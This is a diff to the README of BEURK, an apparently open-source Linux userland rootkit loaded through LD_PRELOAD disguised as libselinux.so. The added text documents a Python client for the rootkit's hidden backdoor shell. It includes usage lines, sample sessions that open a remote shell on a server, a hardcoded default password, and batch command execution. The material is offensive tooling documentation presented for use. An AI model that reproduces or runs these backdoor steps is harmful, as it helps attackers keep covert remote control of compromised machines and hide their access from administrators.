@@ -33,6 +33,7 @@ in order to be able to connect to it.
 The backdoor only opens if the binded port is withing LOW_BACKDOOR_PORT/HIGH_BACKDOOR_PORT
 range. Otherwise, it will ignore the connection request.
 
+# socat-client
 A small socat based client is available on `/utils/socat-client.sh` in order to ease
 shell connection. 
 
@@ -51,6 +52,67 @@ CONTRIBUTING.md  TODO.md     includes       src    x.py
 LICENSE      beurk.conf  installer.sh   tests
 README.md    build       libselinux.so  utils
 beurk@server:~/beurk$ exit
+logout
+beurk@client:~/beurk$
+```
+
+# python-client
+A client is available on `/utils/client.sh` in order to ease
+shell connection. 
+
+#### Demonstration:
+```
+beurk@server:~/beurk$ LD_PRELOAD=./libselinux.so python -m SimpleHTTPServer
+3005
+Serving HTTP on 0.0.0.0 port 3005 ...
+```
+Usage:
+```
+beurk@vagrant:~/beurk$ ./utils/client.py
+./utils/client.py <address> <port> <bind_port> [password] [batch_file]
+beurk@vagrant:~/beurk$
+```
+Connection:
+```
+beurk@client:~/beurk$ ./utils/client.py 127.0.0.1 3005 64835
+beurk@client:~/beurk$ ./utils/client.py 127.0.0.1 3005 64835
+password:
+Welcome to BEURK's hidden shell ...
+beurk@server:/home/vagrant/beurk$ ls
+CONTRIBUTING.md  README.md   includes	    reconfigure  utils
+LICENSE		 TODO.md     libselinux.so  src
+Makefile	 beurk.conf  obj	    tests
+beurk@server:/home/vagrant/beurk$ exit
+logout
+beurk@client:~/beurk$
+```
+Connection with the argument password:
+```
+beurk@client:~/beurk$ ./utils/client.py 127.0.0.1 3005 64835 b3urkR0cks
+
+Welcome to BEURK's hidden shell ...
+beurk@server:/home/vagrant/beurk$ ls
+CONTRIBUTING.md  README.md   includes	    reconfigure  utils
+LICENSE		 TODO.md     libselinux.so  src
+Makefile	 beurk.conf  obj	    tests
+beurk@server:/home/vagrant/beurk$ exit
+logout
+beurk@client:~/beurk$
+```
+Connection with a batch:
+```
+beurk@client:~/beurk$ cat batch.txt
+ls
+echo "i am a batch"
+exit
+beurk@client:~/beurk$ ./utils/client.py 127.0.0.1 3005 64835 b3urkR0cks batch.txt
+beurk@vagrant:/home/vagrant/beurk$ ls
+CONTRIBUTING.md  README.md  beurk.conf	   obj		tests
+LICENSE		 TODO.md    includes	   reconfigure	utils
+Makefile	 batch.txt  libselinux.so  src
+beurk@server:/home/vagrant/beurk$ echo "i am a batch"
+i am a batch
+beurk@server:/home/vagrant/beurk$ exit
 logout
 beurk@client:~/beurk$
 ```
